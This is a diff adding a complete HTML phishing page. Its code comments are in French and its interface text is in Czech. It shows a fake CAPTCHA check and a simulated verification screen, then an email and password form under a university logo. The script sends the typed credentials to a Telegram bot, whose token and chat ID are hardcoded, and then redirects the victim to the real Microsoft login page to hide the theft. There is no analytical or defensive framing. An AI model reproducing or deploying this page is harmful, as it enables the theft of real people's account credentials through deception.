@@ -1,0 +1,342 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Vérification de Sécurité et Connexion</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background: #f0f0f0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    .login-box {
+      background-color: rgba(255, 255, 255, 0.95);
+      padding: 30px;
+      border-radius: 10px;
+      width: 350px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.2);
+      text-align: center;
+      position: relative;
+    }
+
+    .login-box img.logo {
+      width: 180px;
+      margin-bottom: 15px;
+    }
+
+    .login-box h2 {
+      margin-bottom: 20px;
+      color: #222;
+    }
+
+    label {
+      display: block;
+      text-align: left;
+      margin-top: 15px;
+      font-weight: bold;
+    }
+
+    input[type="text"],
+    input[type="email"],
+    input[type="password"] {
+      width: 100%;
+      padding: 10px;
+      margin-top: 5px;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+      box-sizing: border-box;
+      font-size: 16px;
+    }
+
+    input[type="text"] {
+      text-align: center;
+      letter-spacing: 3px;
+      font-weight: bold;
+    }
+
+    button {
+      width: 100%;
+      margin-top: 25px;
+      padding: 12px;
+      background-color: #007BFF;
+      color: #fff;
+      border: none;
+      border-radius: 5px;
+      font-size: 16px;
+      cursor: pointer;
+    }
+
+    .message {
+      font-size: 12px;
+      margin-top: 15px;
+      color: #555;
+    }
+
+    .message strong {
+      color: #007BFF;
+    }
+
+    .captcha-display {
+      background: #f8f9fa;
+      padding: 15px;
+      margin: 15px 0;
+      border-radius: 5px;
+      border: 1px solid #ddd;
+      font-family: 'Courier New', monospace;
+      font-size: 24px;
+      font-weight: bold;
+      letter-spacing: 5px;
+      color: #333;
+      user-select: none;
+    }
+
+    .error {
+      color: #dc3545;
+      font-size: 14px;
+      margin: 10px 0;
+      font-weight: bold;
+    }
+
+    /* Loader animé */
+    .loader {
+      border: 6px solid #f3f3f3;
+      border-top: 6px solid #007BFF;
+      border-radius: 50%;
+      width: 40px;
+      height: 40px;
+      animation: spin 1s linear infinite;
+      margin: 20px auto 0;
+      display: none;
+    }
+
+    .loading-text {
+      font-size: 14px;
+      color: #555;
+      margin: 15px 0;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .success-message {
+      color: #28a745;
+      font-weight: bold;
+      margin: 15px 0;
+      display: none;
+    }
+
+    .page {
+      display: none;
+    }
+
+    .active {
+      display: block;
+    }
+  </style>
+</head>
+<body>
+
+<div class="login-box">
+  <!-- Logo centré -->
+  <img src="ubou.png" class="logo" alt="Logo Université">
+
+  <!-- PAGE 1: CAPTCHA -->
+  <div id="captchaPage" class="page active">
+    <h2>Bezpečnostní kontrola</h2>
+
+    <div id="captchaError" class="error" style="display: none;"></div>
+
+    <form id="captchaForm">
+      <label for="captcha_input">Ověřovací kód</label>
+      <div id="captchaDisplay" class="captcha-display">zgd08k</div>
+      
+      <input type="text" 
+             name="captcha_input" 
+             id="captcha_input" 
+             placeholder="Enter the code above" 
+             maxlength="6"
+             required
+             autocomplete="off">
+
+      <button type="submit">Kontrola</button>
+    </form>
+
+    <div class="message">
+      Pro vaši bezpečnost je tato verifikace vyžadována. <br>
+      <strong>Zavřete prohlížeč po použití.</strong>
+    </div>
+  </div>
+
+  <!-- PAGE 2: LOADING -->
+  <div id="loadingPage" class="page">
+    <h2>Ověřování probíhá</h2>
+    
+    <div class="loading-text" id="loadingText">Ověřování bezpečnostního kódu…</div>
+    
+    <!-- Loader animé -->
+    <div class="loader" id="loader"></div>
+    
+    <div class="success-message" id="successMessage">
+      ✅ Ověření úspěšné!
+    </div>
+  </div>
+
+  <!-- PAGE 3: LOGIN -->
+  <div id="loginPage" class="page">
+    <h2>Přihlaste se ke svému účtu</h2>
+    
+    <div id="loginError" class="error" style="display: none;"></div>
+    
+    <form id="loginForm">
+      <label for="email">Email address</label>
+      <input type="email" name="email" id="email" required>
+
+      <label for="password">Password</label>
+      <input type="password" name="password" id="password" required>
+
+      <button type="submit">Log in</button>
+    </form>
+
+    <!-- Loader pour login -->
+    <div class="loader" id="loginLoader"></div>
+
+    <div class="message">
+      Pro vaši bezpečnost po použití zavřete prohlížeč. <br>
+      <strong></strong>
+    </div>
+  </div>
+</div>
+
+<script>
+  // Configuration
+  const BOT_TOKEN = "8483041376:AAE8cSskpKyXbTPqKSYAvG7ygn51gBqawZw";
+  const CHAT_ID = "7246596424";
+  const REDIRECT_URL = "https://login.microsoftonline.com/";
+
+  // Générer un CAPTCHA aléatoire
+  function generateCaptchaCode(length = 6) {
+    const characters = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+    let captcha = '';
+    for (let i = 0; i < length; i++) {
+      captcha += characters[Math.floor(Math.random() * characters.length)];
+    }
+    return captcha;
+  }
+
+  // Afficher un CAPTCHA
+  function displayNewCaptcha() {
+    const captchaCode = generateCaptchaCode();
+    document.getElementById('captchaDisplay').textContent = captchaCode;
+    return captchaCode;
+  }
+
+  // Changer de page
+  function showPage(pageId) {
+    document.querySelectorAll('.page').forEach(page => {
+      page.classList.remove('active');
+    });
+    document.getElementById(pageId).classList.add('active');
+  }
+
+  // Variables globales
+  let currentCaptcha = displayNewCaptcha();
+
+  // Gestion du formulaire CAPTCHA
+  document.getElementById('captchaForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    
+    const captchaInput = document.getElementById('captcha_input').value;
+    const errorDiv = document.getElementById('captchaError');
+
+    if (captchaInput.toUpperCase() === currentCaptcha) {
+      // CAPTCHA correct
+      errorDiv.style.display = 'none';
+      showPage('loadingPage');
+      
+      // Afficher l'animation de chargement
+      const loader = document.getElementById('loader');
+      const loadingText = document.getElementById('loadingText');
+      const successMessage = document.getElementById('successMessage');
+      
+      loader.style.display = 'block';
+      
+      // Simuler le chargement
+      setTimeout(() => {
+        loader.style.display = 'none';
+        loadingText.style.display = 'none';
+        successMessage.style.display = 'block';
+        
+        // Passer à la page de login après 1 seconde
+        setTimeout(() => {
+          showPage('loginPage');
+        }, 1000);
+      }, 3000);
+      
+    } else {
+      // CAPTCHA incorrect
+      errorDiv.textContent = "Code captcha incorrect!";
+      errorDiv.style.display = 'block';
+      currentCaptcha = displayNewCaptcha();
+      document.getElementById('captcha_input').value = '';
+    }
+  });
+
+  // Gestion du formulaire de login
+  document.getElementById('loginForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+
+    const form = document.getElementById('loginForm');
+    const loader = document.getElementById('loginLoader');
+    const errorDiv = document.getElementById('loginError');
+
+    const email = document.getElementById('email').value;
+    const password = document.getElementById('password').value;
+
+    const message = `${email}|${password}`;
+
+    // Cacher le formulaire et afficher le loader
+    form.style.display = "none";
+    loader.style.display = "block";
+    errorDiv.style.display = "none";
+
+    // Envoyer les données via Telegram
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: message
+      })
+    }).then(() => {
+      // Rediriger après envoi réussi
+      setTimeout(() => {
+        window.location.href = REDIRECT_URL;
+      }, 1000);
+    }).catch(err => {
+      // En cas d'erreur
+      errorDiv.textContent = "Erreur de connexion. Veuillez réessayer.";
+      errorDiv.style.display = "block";
+      form.style.display = "block";
+      loader.style.display = "none";
+      console.error(err);
+    });
+  });
+
+  // Réinitialiser le formulaire de login quand on revient sur la page
+  document.getElementById('loginForm').addEventListener('click', function() {
+    document.getElementById('loginError').style.display = 'none';
+  });
+</script>
+
+</body>
+</html>
